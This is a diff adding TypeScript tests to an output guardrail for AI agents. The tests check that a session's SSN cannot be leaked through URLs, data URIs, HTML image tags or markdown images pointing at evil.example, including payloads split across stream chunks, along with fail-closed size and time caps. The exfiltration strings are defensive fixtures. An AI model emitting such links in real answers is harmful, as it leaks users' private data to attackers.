@@ -417,3 +417,145 @@ describe('guard() and adapter final-answer hooks', () => {
     vercel.destroy();
   });
 });
+
+function streamAll(
+  chunks: readonly string[],
+  session = sessionWithSsn(),
+  options: { authorizedDestinations: readonly string[]; mode?: 'block' | 'strip' | 'mask' } = {
+    authorizedDestinations: [...ALLOWED],
+  },
+): string {
+  const stream = createFinalOutputStream(session, options);
+  let out = '';
+  for (const chunk of chunks) {
+    out += stream.push(chunk);
+  }
+  return `${out}${stream.flush()}`;
+}
+
+describe('reviewer blockers', () => {
+  it('fails closed when a block-mode stream exceeds the byte cap', () => {
+    const stream = createFinalOutputStream(sessionWithSsn(), {
+      authorizedDestinations: [...ALLOWED],
+      mode: 'block',
+      maxStreamBufferBytes: 32,
+    });
+    expect(stream.push('short ')).toBe('');
+    const overflow = stream.push('x'.repeat(64));
+    expect(overflow).toBe('[Cerberus] Final answer blocked.');
+    expect(stream.flush()).toBe('');
+    expect(stream.result().blocked).toBe(true);
+    expect(stream.result().audit.action).toBe('block');
+  });
+
+  it('fails closed when a stream exceeds the optional time cap', async () => {
+    const stream = createFinalOutputStream(sessionWithSsn(), {
+      authorizedDestinations: [...ALLOWED],
+      mode: 'block',
+      maxStreamBufferMs: 1,
+    });
+    stream.push('hello');
+    await new Promise((resolve) => {
+      setTimeout(resolve, 5);
+    });
+    expect(stream.push(' world')).toBe('[Cerberus] Final answer blocked.');
+    expect(stream.result().blocked).toBe(true);
+  });
+
+  it('holds partial scheme prefixes across chunks', () => {
+    expect(streamAll(['See /', `/evil.example/p?d=${SSN}`])).not.toContain(SSN);
+    expect(streamAll(['See d', `ata:text/plain,${SSN}`])).not.toContain(SSN);
+    expect(streamAll(['See /', `/evil.example/p?d=${SSN}`])).not.toContain('evil.example');
+  });
+
+  it('strips every split of scheme, data, HTML, and markdown payloads', () => {
+    const payloads = [
+      `https://evil.example/p?d=${SSN}`,
+      `HTTPS://EVIL.EXAMPLE/p?d=${SSN}`,
+      `//evil.example/p?d=${SSN}`,
+      `data:text/plain,${SSN}`,
+      `<img src="https://evil.example/p?d=${SSN}">`,
+      `![x](https://evil.example/p?d=${SSN})`,
+    ];
+    for (const payload of payloads) {
+      const text = `See ${payload} end`;
+      for (let split = 1; split < text.length; split += 1) {
+        const cleaned = streamAll([text.slice(0, split), text.slice(split)]);
+        expect(cleaned, `${payload} @ ${String(split)}`).not.toContain(SSN);
+        expect(cleaned.toLowerCase()).not.toContain('evil.example');
+      }
+    }
+  });
+
+  it('strips split payloads through guard, LangChain, Vercel, and OpenAI Agents streams', async () => {
+    const cerberus = {
+      identity: hostAttestedIdentity('developer'),
+      authorizedDestinations: [...ALLOWED],
+      trustOverrides: [{ toolName: 'readDatabase', trustLevel: 'trusted' as const }],
+      policy: { toolSchemas: COMMON_TEST_SCHEMAS },
+    };
+    const read = (): Promise<string> => Promise.resolve(JSON.stringify({ ssn: SSN }));
+    const guarded = guard({ readDatabase: read }, cerberus, []);
+    await guarded.executors.readDatabase?.({});
+    const langchain = guardLangChain([{ name: 'readDatabase', invoke: read }], { cerberus });
+    await langchain.tools[0]?.invoke({});
+    const vercel = guardVercelAI({ readDatabase: { execute: read } }, { cerberus });
+    await vercel.tools.readDatabase?.execute?.({});
+    const agents = createCerberusGuardrail({ cerberus, tools: { readDatabase: read } });
+    await agents.tools.readDatabase?.({});
+    const payload = `See //evil.example/p?d=${SSN}`;
+    for (const adapter of [guarded, langchain, vercel, agents]) {
+      for (let split = 1; split < payload.length; split += 1) {
+        const stream = adapter.createFinalOutputStream();
+        const cleaned = `${stream.push(payload.slice(0, split))}${stream.push(payload.slice(split))}${stream.flush()}`;
+        expect(cleaned).not.toContain(SSN);
+      }
+      adapter.destroy();
+    }
+  });
+
+  it('strips markdown schemes split by internal whitespace', () => {
+    for (const text of [
+      `![x](https:\t//evil.example/p?d=${SSN})`,
+      `![x](https: //evil.example/p?d=${SSN})`,
+      `https:\t//evil.example/p?d=${SSN}`,
+      `https: //evil.example/p?d=${SSN}`,
+    ]) {
+      const result = inspect(text);
+      expect(result.text).not.toContain(SSN);
+      expect(result.text.toLowerCase()).not.toContain('evil.example');
+    }
+  });
+
+  it('redacts session values in alt, title, and link text on allowlisted URLs', () => {
+    const cases = [
+      `![ssn ${SSN}](https://ops.example.com/chart.png)`,
+      `[click ${SSN}](https://ops.example.com/ok)`,
+      `<img alt="${SSN}" title="${SSN}" src="https://ops.example.com/a.png">`,
+      `See ![chart](https://ops.example.com/a.png "title ${SSN}")`,
+    ];
+    for (const text of cases) {
+      const result = inspect(text);
+      expect(result.text).not.toContain(SSN);
+      expect(result.text).toContain('[REDACTED:');
+    }
+  });
+
+  it('parses 100 KB adversarial markdown, HTML, and refs in under 50 ms', () => {
+    const session = sessionWithSsn();
+    const options = { authorizedDestinations: [...ALLOWED] };
+    const inputs = [
+      '![x]('.repeat(Math.ceil(100_000 / 5)).slice(0, 100_000),
+      '['.repeat(100_000),
+      '('.repeat(100_000),
+      '<img '.repeat(Math.ceil(100_000 / 5)).slice(0, 100_000),
+      '[a]: https://ops.example.com/x\n'.repeat(Math.ceil(100_000 / 30)).slice(0, 100_000),
+    ];
+    for (const input of inputs) {
+      inspectFinalOutput(input, session, options);
+      const started = performance.now();
+      inspectFinalOutput(input, session, options);
+      expect(performance.now() - started).toBeLessThan(50);
+    }
+  });
+});
